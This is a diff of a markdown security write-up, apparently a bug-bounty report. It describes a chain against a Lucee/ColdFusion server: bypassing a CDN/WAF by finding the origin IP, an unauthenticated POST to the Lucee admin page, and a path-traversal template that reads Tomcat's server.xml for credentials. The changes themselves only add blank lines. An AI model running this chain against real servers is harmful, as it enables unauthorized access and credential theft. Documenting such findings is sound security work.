@@ -5,6 +5,7 @@
 P2 multi-step chain: CDN/WAF evasion + unauth Lucee admin access + error-template traversal → LFI.
 
 **Chain:**
+
 1. Directory bruteforcing → `/cfapps/` leaks server FS path in errors
 2. Direct payload blocked by CDN/WAF
 3. Origin IP discovered via passive recon → bypasses WAF
@@ -39,6 +40,7 @@ curl https://target.example.com/cfapps/
 ```
 
 **Origin discovery (passive):**
+
 1. Censys + Shodan for apex domain in TLS cert SANs
 2. DNS history via SecurityTrails / ViewDNS (records predating CDN)
 3. SPF/TXT DNS records — origin IPs sometimes listed
@@ -61,6 +63,7 @@ https://origin.target.example.com/lucee/lucee/admin/web.cfm
 Note: some deployments use `/lucee/admin/server.cfm`. Try both.
 
 **Unauth POST:**
+
 ```http
 POST /lucee/lucee/admin/server.cfm HTTP/1.1
 Host: origin.target.example.com
@@ -100,6 +103,7 @@ curl -sk -X GET \
 ```
 
 **Escalate to credentials:**
+
 ```
 # Change template to:
 ../../../../../../../../usr/share/tomcat/conf/server.xml
